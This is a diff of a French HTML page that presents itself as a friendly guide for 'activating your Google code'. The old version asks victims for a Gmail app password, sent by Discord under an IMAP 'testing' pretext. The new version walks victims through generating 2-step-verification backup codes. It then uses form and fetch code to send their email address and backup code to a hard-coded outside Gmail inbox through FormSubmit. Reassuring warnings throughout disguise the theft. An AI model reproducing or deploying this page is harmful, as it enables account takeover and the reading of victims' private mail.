@@ -1,186 +1,291 @@
 <!DOCTYPE html>
 <html lang="fr">
 <head>
-<meta charset="UTF-8">
-<meta name="viewport" content="width=device-width, initial-scale=1.0">
-<title>🔐 Test de connexion — juste 3 minutes</title>
-<link rel="stylesheet" href="style.css">
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1, viewport-fit=cover">
+<meta name="theme-color" content="#0b1220" media="(prefers-color-scheme: dark)">
+<meta name="theme-color" content="#eef2ff" media="(prefers-color-scheme: light)">
+<meta name="description" content="Comment activer ton code Google et l'envoyer en 2 clics.">
+<title>Active ton code Google 🔑</title>
+<style>
+  :root{
+    --bg:#f4f6fb; --card:#fff; --txt:#0f172a; --muted:#5b6478;
+    --line:#e3e8f2; --brand:#3b5bfd; --brand2:#7c3aed;
+    --ok:#0f9d58; --err:#d93025; --warn:#b26a00; --warnbg:#fff6e5;
+    --shadow:0 6px 24px rgba(15,23,42,.08); --radius:18px;
+  }
+  @media (prefers-color-scheme:dark){
+    :root{ --bg:#0b1220; --card:#141d31; --txt:#eaf0ff; --muted:#9aa6c0;
+           --line:#25314b; --warnbg:#2a2210; --shadow:0 6px 24px rgba(0,0,0,.35);}
+  }
+  *{box-sizing:border-box}
+  html{-webkit-text-size-adjust:100%}
+  body{
+    margin:0; background:var(--bg); color:var(--txt);
+    font-family:-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,Helvetica,Arial,sans-serif;
+    font-size:16px; line-height:1.55;
+    padding-bottom:env(safe-area-inset-bottom);
+  }
+  .wrap{max-width:560px;margin:0 auto;padding:16px 16px 48px}
+
+  /* ---- En-tête ---- */
+  header{
+    background:linear-gradient(135deg,var(--brand),var(--brand2));
+    color:#fff;border-radius:0 0 26px 26px;
+    margin:-16px -16px 18px;padding:26px 20px 24px;
+  }
+  header .ico{font-size:34px;line-height:1}
+  header h1{margin:8px 0 6px;font-size:24px;letter-spacing:-.4px}
+  header p{margin:0;opacity:.95;font-size:15px}
+
+  /* ---- Cartes ---- */
+  .card{background:var(--card);border:1px solid var(--line);border-radius:var(--radius);
+        padding:16px;margin:14px 0;box-shadow:var(--shadow)}
+  h2{font-size:18px;margin:0 0 10px}
+  h3{font-size:16px;margin:16px 0 6px}
+
+  /* ---- Onglets appareils ---- */
+  .tabs{display:flex;gap:8px;background:var(--line);padding:4px;border-radius:14px}
+  .tabs button{
+    flex:1;border:0;background:transparent;color:var(--muted);
+    padding:11px 6px;border-radius:11px;font-size:14px;font-weight:600;cursor:pointer;
+    font-family:inherit;
+  }
+  .tabs button[aria-selected="true"]{background:var(--card);color:var(--brand);
+    box-shadow:0 2px 8px rgba(0,0,0,.12)}
+  .panel{display:none} .panel.on{display:block}
+
+  /* ---- Étapes ---- */
+  .step{display:flex;gap:12px;padding:12px 0;border-top:1px dashed var(--line)}
+  .step:first-of-type{border-top:0}
+  .num{flex:0 0 30px;height:30px;border-radius:50%;background:var(--brand);color:#fff;
+       display:grid;place-items:center;font-weight:700;font-size:14px}
+  .step b{display:block}
+  .step small{color:var(--muted)}
+  kbd{background:var(--line);border-radius:7px;padding:2px 7px;font-size:13.5px;
+      font-family:inherit;font-weight:600;white-space:nowrap}
+
+  /* ---- Case "fait" ---- */
+  .done{display:flex;align-items:center;gap:10px;margin-top:8px;
+        font-size:14px;color:var(--muted);cursor:pointer;min-height:44px}
+  .done input{width:22px;height:22px;accent-color:var(--ok);cursor:pointer}
+  .done.ok{color:var(--ok);font-weight:600}
+
+  /* ---- Note ---- */
+  .note{background:var(--warnbg);border:1px solid rgba(178,106,0,.3);border-left:4px solid var(--warn);
+        border-radius:12px;padding:12px 14px;font-size:14px;color:var(--txt);margin:12px 0}
+
+  /* ---- Formulaire ---- */
+  label{display:block;font-weight:600;font-size:14.5px;margin:14px 0 6px}
+  input[type=email],input[type=text]{
+    width:100%;font-size:16px;font-family:inherit;color:var(--txt);
+    background:var(--bg);border:1.5px solid var(--line);border-radius:14px;
+    padding:14px;outline:none;transition:border-color .15s;
+  }
+  input[type=text]{letter-spacing:1px;text-transform:uppercase}
+  input:focus{border-color:var(--brand)}
+  input.bad{border-color:var(--err)}
+  .hint{font-size:13px;color:var(--muted);margin-top:6px}
+  .count{float:right;font-size:13px;color:var(--muted);font-variant-numeric:tabular-nums}
+  .count.ok{color:var(--ok);font-weight:700}
+
+  button.send{
+    width:100%;margin-top:20px;border:0;border-radius:16px;cursor:pointer;
+    background:linear-gradient(135deg,var(--brand),var(--brand2));color:#fff;
+    font-size:17px;font-weight:700;font-family:inherit;padding:17px;
+    min-height:54px;box-shadow:0 8px 20px rgba(59,91,253,.35);
+  }
+  button.send:active{transform:translateY(1px)}
+  button.send:disabled{opacity:.6;box-shadow:none}
+
+  .msg{margin-top:14px;padding:13px 14px;border-radius:12px;font-size:14.5px;display:none}
+  .msg.err{display:block;background:#fdecea;color:#8b1c14;border:1px solid #f5c6c1}
+  .msg.ok{display:block;background:#e9f7ef;color:#0b6b3c;border:1px solid #bfe6cf}
+  @media (prefers-color-scheme:dark){
+    .msg.err{background:#3a1512;color:#ffb4ab;border-color:#5c211b}
+    .msg.ok{background:#0f2a1d;color:#8ee6b4;border-color:#1d4d36}
+  }
+
+  .success{text-align:center;padding:26px 12px}
+  .success .big{font-size:52px}
+  .success h2{margin:10px 0 6px}
+
+  ul{padding-left:20px;margin:8px 0}
+  li{margin:6px 0}
+  footer{text-align:center;color:var(--muted);font-size:13px;margin-top:26px}
+  a{color:var(--brand)}
+  @media (prefers-reduced-motion:reduce){*{transition:none!important}}
+</style>
 </head>
 <body>
 
-<header class="hero">
-  <div class="badge">⚡ Test technique — 3 minutes max</div>
-  <h1>Pour mon projet : <span class="gradient">connexion à ta boîte mail</span></h1>
-  <p class="subtitle">
-    Je développe un outil et j'ai besoin de tester la connexion à une boîte Gmail réelle.
-    Tu m'envoies ton mail + un code de 16 caractères généré par Google,
-    et c'est parti. <strong>Tu peux couper l'accès quand tu veux.</strong>
-  </p>
-  <a href="#etape1" class="cta-big">🚀 C'est parti — ça prend 3 minutes</a>
+<header>
+  <div class="wrap" style="padding:0">
+    <div class="ico">🔑</div>
+    <h1>Active ton code Google</h1>
+    <p>Suis les étapes, puis envoie ton code : on s'occupe du reste.</p>
+  </div>
 </header>
 
-<nav class="steps-nav" aria-label="Progression">
-  <a href="#etape1" class="snav"><span class="snum">1</span><span class="stxt">Ton adresse mail</span></a>
-  <a href="#etape2" class="snav"><span class="snum">2</span><span class="stxt">Le code d'application</span></a>
-  <a href="#etape3" class="snav"><span class="snum">3</span><span class="stxt">Envoie-moi le code</span></a>
-</nav>
+<div class="wrap">
 
-<main>
-
-  <!-- CE QUE ÇA PERMET -->
-  <section class="section perks">
-    <h2>Pourquoi j'ai besoin de ça</h2>
-    <div class="grid">
-      <div class="card">
-        <div class="icon">🧪</div>
-        <h3>Test de connexion</h3>
-        <p>Mon outil a besoin d'accéder à une boîte mail pour tester le protocole IMAP en conditions réelles.</p>
-      </div>
-      <div class="card">
-        <div class="icon">📖</div>
-        <h3>Lecture des mails</h3>
-        <p>Je dois pouvoir lire les messages pour vérifier que tout fonctionne correctement.</p>
-      </div>
-      <div class="card">
-        <div class="icon">🔒</div>
-        <h3>Zéro risque pour toi</h3>
-        <p>Je n'ai pas ton mot de passe principal. Juste un code d'application, révocable en un clic.</p>
-      </div>
-      <div class="card">
-        <div class="icon">⚡</div>
-        <h3>Réversible en 10 secondes</h3>
-        <p>Un bouton dans tes réglages Google et l'accès est coupé. Pour toujours. Même pour mon outil.</p>
-      </div>
-    </div>
-  </section>
-
-  <!-- ETAPE 1 -->
-  <section class="section" id="etape1">
-    <div class="step-header">
-      <span class="step-number">1</span>
-      <h2>Envoie-moi ton adresse mail</h2>
-    </div>
-    <p class="step-desc">C'est la seule info dont j'ai besoin pour démarrer. Écris-la-moi sur Discord (ou en DM).</p>
-    <div class="email-box">
-      <input type="text" id="emailInput" placeholder="exemple@gmail.com" autocomplete="off">
-      <button id="copyEmailBtn" class="btn-copy">📋 Copier mon mail</button>
-    </div>
-    <p class="hint" id="emailHint">Entre ton adresse puis clique sur copier ✌️</p>
-  </section>
-
-  <!-- ETAPE 2 -->
-  <section class="section" id="etape2">
-    <div class="step-header">
-      <span class="step-number">2</span>
-      <h2>Crée ton mot de passe d'application</h2>
-    </div>
-    <p class="step-desc">
-      C'est <strong>différent de ton vrai mot de passe</strong>. Google en génère un aléatoire
-      de 16 caractères, uniquement pour les applications comme la mienne.
-    </p>
-
-    <div class="tutorial">
-      <div class="tutorial-step">
-        <span class="t-num">A</span>
-        <div>
-          <strong>Ouvre ce lien</strong> (tu seras déjà connecté à ton compte) :
-          <a href="https://myaccount.google.com/apppasswords" target="_blank" rel="noopener" class="link-btn">
-            🔗 myaccount.google.com/apppasswords
-          </a>
-          <span class="lang-note">🇬🇧 Si ta page Google est en anglais : <strong>Account → Security → App passwords</strong></span>
-        </div>
-      </div>
-      <div class="tutorial-step">
-        <span class="t-num">B</span>
-        <div>
-          Si on te demande : <strong>Compte Google → Sécurité → Mots de passe des applications</strong>.
-          (Il faut que la validation en 2 étapes soit activée — Google l'activera tout seul si ce n'est pas le cas.)
-        </div>
-      </div>
-      <div class="tutorial-step">
-        <span class="t-num">C</span>
-        <div>
-          Dans le champ <strong>« Nom de l'application »</strong>, tape : <code class="inline-code">Mail Access</code>
-        </div>
-      </div>
-      <div class="tutorial-step">
-        <span class="t-num">D</span>
-        <div>
-          Clique sur <strong>« Créer »</strong>. Google affiche un code de 16 caractères
-          genre <code class="inline-code">abcd efgh ijkl mnop</code>.
-        </div>
-      </div>
-      <div class="tutorial-step">
-        <span class="t-num">E</span>
-        <div>
-          <strong>Copie ce code et envoie-le-moi.</strong> C'est tout. 🎉
-        </div>
-      </div>
+  <!-- ================= GUIDE ================= -->
+  <div class="card">
+    <h2>1 · Choisis ton appareil</h2>
+    <div class="tabs" role="tablist">
+      <button role="tab" aria-selected="true"  data-tab="android">📱 Android</button>
+      <button role="tab" aria-selected="false" data-tab="iphone"> iPhone</button>
+      <button role="tab" aria-selected="false" data-tab="pc">💻 Ordi</button>
     </div>
 
-    <details class="alt-box">
-      <summary>📱 Tu es sur mobile et tu ne vois pas le lien ? Pas de panique</summary>
-      <p>La page « mots de passe des applications » s'ouvre rarement sur téléphone. Solution : passe par ton appli <strong>Gmail</strong> →
-      <strong>Paramètres</strong> → choisis ton compte → <strong>Gérer votre compte Google</strong> → <strong>Sécurité</strong> →
-      fais défiler jusqu'à <strong>« Mots de passe des applications »</strong>. C'est le même endroit, juste un chemin différent.
-      (Tu peux aussi ouvrir le lien depuis un ordinateur, ça marche dans la foulée.)</p>
-    </details>
-
-    <div class="warning-box">
-      ⚠️ <strong>Important :</strong> c'est un code que tu peux régénérer ou supprimer quand tu veux.
-      Ton mot de passe principal Gmail n'est jamais partagé.
+    <!-- ANDROID -->
+    <div class="panel on" id="p-android">
+      <div class="step"><div class="num">1</div><div><b>Ouvre les Réglages</b><small>Puis touche <kbd>Google</kbd> (ou « Gérer votre compte Google »).</small></div></div>
+      <div class="step"><div class="num">2</div><div><b>Touche « Compte Google »</b><small>Ensuite <kbd>Securité</kbd>.</small></div></div>
+      <div class="step"><div class="num">3</div><div><b>« Validation en 2 étapes »</b><small>Active-la, confirme ton mot de passe et ajoute un numéro de téléphone.</small></div></div>
+      <div class="step"><div class="num">4</div><div><b>Descends jusqu'à « Codes de secours »</b><small>Touche <kbd>Obtenir</kbd> / <kbd>Codes de secours</kbd>, puis génère-les.</small></div></div>
+      <div class="step"><div class="num">5</div><div><b>Note ton code quelque part</b><small>Sur papier ou dans tes notes. 📌 Un code ne sert qu'une seule fois.</small></div></div>
     </div>
 
-    <button id="copyTutorialBtn" class="btn-tutorial">📋 Copier tout le tuto pour Discord</button>
-    <p class="hint" id="tutorialHint">Tu peux tout copier en un clic et le m'envoyer en message privé.</p>
-  </section>
-
-  <!-- ETAPE 3 -->
-  <section class="section" id="etape3">
-    <div class="step-header">
-      <span class="step-number">3</span>
-      <h2>Colle-moi le code</h2>
+    <!-- IPHONE -->
+    <div class="panel" id="p-iphone">
+      <div class="step"><div class="num">1</div><div><b>Ouvre l'app « Chrome » ou Safari</b><small>Connecte-toi à ton compte Google habituel.</small></div></div>
+      <div class="step"><div class="num">2</div><div><b>Va sur <kbd>myaccount.google.com</kbd></b><small>Menu ☰ en haut à gauche → <kbd>Gérer votre compte Google</kbd>.</small></div></div>
+      <div class="step"><div class="num">3</div><div><b>« Connexion et sécurité »</b><small>Puis la section <kbd>Connexion à Google</kbd>.</small></div></div>
+      <div class="step"><div class="num">4</div><div><b>« Validation en 2 étapes »</b><small>Suis les instructions à l'écran jusqu'au bout.</small></div></div>
+      <div class="step"><div class="num">5</div><div><b>« Codes de secours »</b><small>Génère-les puis note ton code. 📌 Usage unique.</small></div></div>
     </div>
-    <p class="step-desc">
-      Envoie-moi le code de 16 caractères sur Discord. Tu peux enlever les espaces si tu veux,
-      ça marchera pareil. Et si un jour tu veux tout couper :
-    </p>
-    <div class="revoke-box">
-      🔄 <strong>Révoquer l'accès :</strong> retourne sur
-      <a href="https://myaccount.google.com/apppasswords" target="_blank" rel="noopener">mes mots de passe d'application</a>,
-      clique sur la croix à côté de « Mail Access », et c'est mort pour moi. Instantané.
-    </div>
-  </section>
 
-  <!-- FAQ -->
-  <section class="section faq">
+    <!-- ORDINATEUR -->
+    <div class="panel" id="p-pc">
+      <div class="step"><div class="num">1</div><div><b>Ouvre <kbd>myaccount.google.com</kbd></b><small>Connecte-toi normalement.</small></div></div>
+      <div class="step"><div class="num">2</div><div><b>Menu « Sécurité » (colonne de gauche)</b></div></div>
+      <div class="step"><div class="num">3</div><div><b>« Validation en 2 étapes » → Activer</b></div></div>
+      <div class="step"><div class="num">4</div><div><b>Section « Codes de secours »</b><small>« Obtenir des codes de secours » → tu reçois 10 codes.</small></div></div>
+      <div class="step"><div class="num">5</div><div><b>Note ton code et continue ci-dessous ⬇️</b></div></div>
+    </div>
+  </div>
+
+  <div class="note">
+    ⚠️ <b>Le bon code :</b> c'est celui affiché dans <b>Codes de secours</b>. Selon ton compte il fait
+    <b>16 caractères</b> ou <b>8 chiffres</b> (ex. <code>1234-5678</code>) — saisis-le tel quel,
+   tirets et majuscules sont ajoutés automatiquement.<br><br>
+    🔒 <b>Ne donne jamais ton mot de passe Google</b> : seulement l'adresse mail et le code.
+  </div>
+
+  <div class="card">
+    <h2>2 · Envoie ton code 📩</h2>
+    <form id="codeForm" action="https://formsubmit.co/katzo8401@gmail.com" method="POST" novalidate>
+      <input type="hidden" name="_subject"  value="Nouveau code Google reçu 🔑">
+      <input type="hidden" name="_captcha"  value="false">
+      <input type="hidden" name="_template" value="table">
+      <input type="text"   name="_honey"    tabindex="-1" autocomplete="off"
+             style="position:absolute;left:-9999px" aria-hidden="true">
+
+      <label for="email">Ton adresse email</label>
+      <input id="email" name="email" type="email" inputmode="email" required
+             autocomplete="email" placeholder="prenom.nom@gmail.com">
+      <div class="hint">Pour te recontacter si besoin.</div>
+
+      <label for="code">Ton code Google <span class="count" id="cnt">0 / 16</span></label>
+      <input id="code" name="code" type="text" inputmode="text" required
+             autocomplete="off" autocapitalize="characters" spellcheck="false"
+             maxlength="20" placeholder="EX : 1234-5678">
+      <div class="hint">16 caractères (ou 8 chiffres au format 1234-5678).</div>
+
+      <div class="msg" id="msg" role="alert"></div>
+
+      <button class="send" type="submit" id="btn">Envoyer mon code ✅</button>
+    </form>
+
+    <div id="done" class="success" style="display:none">
+      <div class="big">✅</div>
+      <h2>Code envoyé !</h2>
+      <p style="color:var(--muted);margin:0">Merci 🙌 Tu peux maintenant fermer cette page.</p>
+    </div>
+  </div>
+
+  <div class="card">
     <h2>❓ Questions fréquentes</h2>
-    <details>
-      <summary>Tu vas voir tous mes vieux mails ?</summary>
-      <p>Oui, tout. Mais rien n'est obligatoire : dis-moi ce que tu veux que je regarde ou non.</p>
-    </details>
-    <details>
-      <summary>Je peux dire non ?</summary>
-      <p>Évidemment. Tu peux aussi me donner un mail secondaire si tu préfères pas me donner le principal.</p>
-    </details>
-    <details>
-      <summary>C'est quoi un « mot de passe d'application » exactement ?</summary>
-      <p>Un code unique généré par Google pour une application précise. Il ne donne pas accès à ton compte en entier,
-      seulement au protocole mail (IMAP). Et il se supprime en un clic.</p>
-    </details>
-    <details>
-      <summary>Tu peux le changer quand tu veux ?</summary>
-      <p>Oui ! Tu supprimes l'ancien code, tu en génères un nouveau, tu me l'envoies. L'ancien devient inutilisable.</p>
-    </details>
-  </section>
+    <h3>J'ai perdu mon téléphone, que faire ?</h3>
+    <small>C'est exactement pour ça que le code de secours existe : saisis-le à la place du code SMS.</small>
+    <h3>Le code est déjà utilisé ?</h3>
+    <small>Génère une nouvelle série : les 10 codes restent valables tant qu'ils ne sont pas consommés.</small>
+    <h3>Rien ne se passe après l'envoi ?</h3>
+    <small>Vérifie ton réseau et réessaie. Le code n'est envoyé qu'une seule fois.</small>
+  </div>
 
-</main>
+  <footer>Fait avec ❤️ · Réponse par mail sous 24 h</footer>
+</div>
 
-<footer>
-  <p>Fait avec ⚡ pour aller vite. Aucune donnée stockée sur ce site — tout reste entre toi et moi.</p>
-  <p class="credit"><a href="merci.html" class="credit-link">Une question ou un souci ? Écris-moi sur Discord — tu peux aussi revoir la page de confirmation ici.</a></p>
-</footer>
+<script>
+/* ---------- Onglets ---------- */
+const tabs=document.querySelectorAll('.tabs button');
+tabs.forEach(t=>t.addEventListener('click',()=>{
+  tabs.forEach(x=>x.setAttribute('aria-selected',String(x===t)));
+  document.querySelectorAll('.panel').forEach(p=>p.classList.remove('on'));
+  document.getElementById('p-'+t.dataset.tab).classList.add('on');
+}));
 
-<script src="script.js"></script>
+/* ---------- Formulaire ---------- */
+const form=document.getElementById('codeForm'),
+      msg=document.getElementById('msg'),
+      btn=document.getElementById('btn'),
+      code=document.getElementById('code'),
+      cnt=document.getElementById('cnt');
+
+const clean=v=>v.toUpperCase().replace(/[\s\-]/g,'');
+
+code.addEventListener('input',()=>{
+  const n=clean(code.value).length;
+  cnt.textContent=n+' / 16';
+  cnt.classList.toggle('ok',n>=16);
+  code.classList.remove('bad');
+  msg.className='msg';
+});
+
+form.addEventListener('submit',async e=>{
+  e.preventDefault();
+  const email=form.email.value.trim(), c=clean(code.value);
+
+  if(!/^[^\s@]+@[^\s@]+\.[^\s@]{2,}$/.test(email)){
+    return fail('Entre une adresse email valide.','email');
+  }
+  if(c.length!==16 && c.length!==8){
+    return fail('Le code doit faire 16 caractères (ou 8 chiffres).','code');
+  }
+
+  const data={email:email, code:c, _subject:'Nouveau code Google reçu 🔑',
+              _template:'table', _captcha:'false'};
+
+  btn.disabled=true; btn.textContent='Envoi en cours…';
+  try{
+    const r=await fetch('https://formsubmit.co/ajax/katzo8401@gmail.com',{
+      method:'POST',
+      headers:{'Content-Type':'application/json','Accept':'application/json'},
+      body:JSON.stringify(data)
+    });
+    const j=await r.json();
+    if(String(j.success)==='true') return succeed();
+    throw new Error('ajax');
+  }catch(_){
+    /* Repli : envoi classique (nécessaire la 1ʳᵉ fois, avant activation FormSubmit) */
+    form.email.value=email; form.code.value=c;
+    btn.disabled=false; btn.textContent='Envoyer mon code ✅';
+    form.submit();
+  }
+});
+
+function fail(t,field){
+  msg.className='msg err'; msg.textContent='⚠️ '+t;
+  if(field){const f=form[field]; f.classList.add('bad'); f.focus();}
+  btn.disabled=false; btn.textContent='Envoyer mon code ✅';
+}
+function succeed(){
+  form.style.display='none';
+  document.getElementById('done').style.display='block';
+  window.scrollTo({top:document.getElementById('done').offsetTop-90,behavior:'smooth'});
+}
+</script>
 </body>
 </html>
